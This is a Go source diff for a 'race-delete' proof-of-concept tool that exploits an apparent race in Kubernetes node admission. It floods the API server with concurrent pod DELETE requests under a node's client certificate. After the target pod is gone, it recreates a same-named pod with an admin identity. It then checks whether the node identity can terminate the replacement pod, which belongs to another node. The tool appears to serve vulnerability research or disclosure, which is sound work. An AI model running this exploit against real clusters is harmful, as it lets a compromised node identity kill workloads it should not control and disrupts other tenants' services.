@@ -15,73 +15,122 @@ import (
 	"time"
 )
 
-type statusResponse struct {
-	Status  string `json:"status"`
-	Reason  string `json:"reason"`
-	Message string `json:"message"`
-	Details struct {
-		UID string `json:"uid"`
-	} `json:"details"`
-	Metadata struct {
-		UID               string `json:"uid"`
-		DeletionTimestamp string `json:"deletionTimestamp"`
-	} `json:"metadata"`
-}
-
-type deleteOptions struct {
-	APIVersion         string `json:"apiVersion"`
-	Kind               string `json:"kind"`
-	GracePeriodSeconds int64  `json:"gracePeriodSeconds"`
-}
-
-func mustRead(path string) []byte {
+func readFile(path string) []byte {
 	b, err := os.ReadFile(path)
 	if err != nil {
-		panic(err)
+		fmt.Fprintf(os.Stderr, "read %s: %v\n", path, err)
+		os.Exit(2)
 	}
 	return b
 }
 
-func main() {
-	if len(os.Args) != 10 {
-		fmt.Fprintln(os.Stderr, "usage: race-delete <server> <ca.pem> <client-cert.pem> <client-key.pem> <namespace> <pod> <old-uid> <duration-seconds> <workers>")
-		os.Exit(2)
-	}
-	server, caPath, certPath, keyPath := os.Args[1], os.Args[2], os.Args[3], os.Args[4]
-	namespace, podName, oldUID := os.Args[5], os.Args[6], os.Args[7]
-	durationSeconds, _ := strconv.Atoi(os.Args[8])
-	workers, _ := strconv.Atoi(os.Args[9])
-
-	pair, err := tls.X509KeyPair(mustRead(certPath), mustRead(keyPath))
+func makeClient(caPath, certPath, keyPath string, maxConns int) *http.Client {
+	pair, err := tls.X509KeyPair(readFile(certPath), readFile(keyPath))
 	if err != nil {
-		fmt.Fprintf(os.Stderr, "load kubelet client certificate/key: %v\n", err)
+		fmt.Fprintf(os.Stderr, "load client certificate/key: %v\n", err)
 		os.Exit(2)
 	}
-	caPool := x509.NewCertPool()
-	if !caPool.AppendCertsFromPEM(mustRead(caPath)) {
+	roots := x509.NewCertPool()
+	if !roots.AppendCertsFromPEM(readFile(caPath)) {
 		fmt.Fprintln(os.Stderr, "failed to load cluster CA")
 		os.Exit(2)
 	}
-	transport := &http.Transport{
-		TLSClientConfig: &tls.Config{
-			RootCAs:      caPool,
-			Certificates: []tls.Certificate{pair},
-			MinVersion:   tls.VersionTLS12,
+	return &http.Client{
+		Transport: &http.Transport{
+			TLSClientConfig: &tls.Config{
+				RootCAs:      roots,
+				Certificates: []tls.Certificate{pair},
+				MinVersion:   tls.VersionTLS12,
+			},
+			MaxIdleConns:        maxConns,
+			MaxIdleConnsPerHost: maxConns,
+			IdleConnTimeout:     10 * time.Second,
 		},
-		MaxIdleConns:        workers * 2,
-		MaxIdleConnsPerHost: workers * 2,
-		IdleConnTimeout:     10 * time.Second,
+		Timeout: 3 * time.Second,
 	}
-	client := &http.Client{Transport: transport, Timeout: 3 * time.Second}
-	bodyImmediate, _ := json.Marshal(deleteOptions{APIVersion: "v1", Kind: "DeleteOptions", GracePeriodSeconds: 0})
-	bodyGraceful, _ := json.Marshal(deleteOptions{APIVersion: "v1", Kind: "DeleteOptions", GracePeriodSeconds: 30})
-	var useGraceful atomic.Bool
-	url := fmt.Sprintf("%s/api/v1/namespaces/%s/pods/%s", server, namespace, podName)
+}
+
+func responseField(raw []byte, parent, field string) string {
+	var doc map[string]any
+	if json.Unmarshal(raw, &doc) != nil {
+		return ""
+	}
+	value, ok := doc[parent].(map[string]any)
+	if !ok {
+		return ""
+	}
+	s, _ := value[field].(string)
+	return s
+}
+
+func main() {
+	if len(os.Args) != 13 {
+		fmt.Fprintln(os.Stderr, "usage: race-delete <server> <ca> <node-cert> <node-key> <admin-cert> <admin-key> <namespace> <pod> <old-uid> <duration-seconds> <workers> <replacement-pod-json>")
+		os.Exit(2)
+	}
+	server := os.Args[1]
+	caPath := os.Args[2]
+	nodeCert := os.Args[3]
+	nodeKey := os.Args[4]
+	adminCert := os.Args[5]
+	adminKey := os.Args[6]
+	namespace := os.Args[7]
+	podName := os.Args[8]
+	oldUID := os.Args[9]
+	durationSeconds, _ := strconv.Atoi(os.Args[10])
+	workers, _ := strconv.Atoi(os.Args[11])
+	replacementBody := readFile(os.Args[12])
+
+	nodeClient := makeClient(caPath, nodeCert, nodeKey, workers*2)
+	adminClient := makeClient(caPath, adminCert, adminKey, 4)
+
+	deleteURL := fmt.Sprintf("%s/api/v1/namespaces/%s/pods/%s", server, namespace, podName)
+	createURL := fmt.Sprintf("%s/api/v1/namespaces/%s/pods", server, namespace)
+	bodyImmediate := []byte(`{"apiVersion":"v1","kind":"DeleteOptions","gracePeriodSeconds":0}`)
+	bodyGraceful := []byte(`{"apiVersion":"v1","kind":"DeleteOptions","gracePeriodSeconds":30}`)
 	deadline := time.Now().Add(time.Duration(durationSeconds) * time.Second)
 
+	var useGraceful atomic.Bool
+	var replacementStarted atomic.Bool
+	var replacementUID atomic.Value
+	var proofSeen atomic.Bool
 	var count200, count403, count404, count429, countOther, countErrors atomic.Int64
 	var outputMu sync.Mutex
 	var wg sync.WaitGroup
+
+	createReplacement := func() {
+		createDeadline := time.Now().Add(2 * time.Second)
+		for time.Now().Before(createDeadline) {
+			req, err := http.NewRequest(http.MethodPost, createURL, bytes.NewReader(replacementBody))
+			if err != nil {
+				countErrors.Add(1)
+				return
+			}
+			req.Header.Set("Content-Type", "application/json")
+			resp, err := adminClient.Do(req)
+			if err != nil {
+				countErrors.Add(1)
+				continue
+			}
+			raw, _ := io.ReadAll(resp.Body)
+			resp.Body.Close()
+			if resp.StatusCode == http.StatusCreated {
+				uid := responseField(raw, "metadata", "uid")
+				replacementUID.Store(uid)
+				_ = os.WriteFile(os.Getenv("NEW_POD_UID_FILE"), []byte(uid), 0600)
+				fmt.Printf("[CREATE] replacement Pod created by in-process admin client: status=%d uid=%s\n", resp.StatusCode, uid)
+				return
+			}
+			if resp.StatusCode != http.StatusConflict {
+				fmt.Printf("[CREATE] replacement Pod creation failed: status=%d body=%s\n", resp.StatusCode, string(raw))
+				countOther.Add(1)
+				return
+			}
+			time.Sleep(time.Millisecond)
+		}
+		fmt.Println("[CREATE] replacement Pod creation timed out waiting for old name to disappear")
+		countErrors.Add(1)
+	}
 
 	for w := 0; w < workers; w++ {
 		wg.Add(1)
@@ -92,13 +141,13 @@ func main() {
 				if useGraceful.Load() {
 					body = bodyGraceful
 				}
-				req, err := http.NewRequest(http.MethodDelete, url, bytes.NewReader(body))
+				req, err := http.NewRequest(http.MethodDelete, deleteURL, bytes.NewReader(body))
 				if err != nil {
 					countErrors.Add(1)
 					continue
 				}
 				req.Header.Set("Content-Type", "application/json")
-				resp, err := client.Do(req)
+				resp, err := nodeClient.Do(req)
 				if err != nil {
 					countErrors.Add(1)
 					continue
@@ -109,27 +158,32 @@ func main() {
 				switch resp.StatusCode {
 				case http.StatusOK, http.StatusAccepted:
 					count200.Add(1)
-					var result statusResponse
-					_ = json.Unmarshal(raw, &result)
-					uid := result.Details.UID
+					uid := responseField(raw, "details", "uid")
 					if uid == "" {
-						uid = result.Metadata.UID
+						uid = responseField(raw, "metadata", "uid")
 					}
+					deletionTimestamp := responseField(raw, "metadata", "deletionTimestamp")
+
 					if uid == oldUID {
-						// Delete the original Pod immediately, then use a non-zero
-						// grace period for the replacement. This makes the vulnerable
-						// admission check a single storage update rather than the
-						// two-stage zero-grace delete path.
 						useGraceful.Store(true)
+						if replacementStarted.CompareAndSwap(false, true) {
+							// Create the replacement synchronously from the same
+							// process as the first successful old-Pod DELETE response.
+							// This removes Shell/kubectl latency from the stale-lister window.
+							createReplacement()
+						}
 					}
+
+					if candidate, ok := replacementUID.Load().(string); ok && candidate != "" && uid == candidate && deletionTimestamp != "" {
+						proofSeen.Store(true)
+						fmt.Printf("[PROOF] Node A DELETE set deletionTimestamp on replacement UID=%s\n", candidate)
+					}
+
 					outputMu.Lock()
 					f, openErr := os.OpenFile(os.Getenv("RESULTS_FILE"), os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0600)
 					if openErr == nil {
-						_, _ = fmt.Fprintf(f, "%s,%d,%s,%s\n", time.Now().Format(time.RFC3339Nano), resp.StatusCode, uid, result.Metadata.DeletionTimestamp)
+						_, _ = fmt.Fprintf(f, "%s,%d,%s,%s\n", time.Now().Format(time.RFC3339Nano), resp.StatusCode, uid, deletionTimestamp)
 						_ = f.Close()
-					}
-					if uid == oldUID {
-						_ = os.WriteFile(os.Getenv("OLD_DELETED_MARKER"), []byte("old Pod deletion observed\n"), 0600)
 					}
 					outputMu.Unlock()
 				case http.StatusForbidden:
@@ -144,8 +198,16 @@ func main() {
 			}
 		}()
 	}
+
 	wg.Wait()
-	transport.CloseIdleConnections()
+	nodeClient.CloseIdleConnections()
+	adminClient.CloseIdleConnections()
 	fmt.Printf("[RACE] HTTP 200/202=%d 403=%d 404=%d 429=%d other=%d errors=%d\n",
 		count200.Load(), count403.Load(), count404.Load(), count429.Load(), countOther.Load(), countErrors.Load())
+	if proofSeen.Load() {
+		fmt.Printf("[RESULT] Node A identity caused cross-node Pod termination for %s\n", podName)
+		os.Exit(0)
+	}
+	fmt.Printf("[NO-REPRO] replacement UID was not observed with deletionTimestamp in this %d second attempt\n", durationSeconds)
+	os.Exit(1)
 }
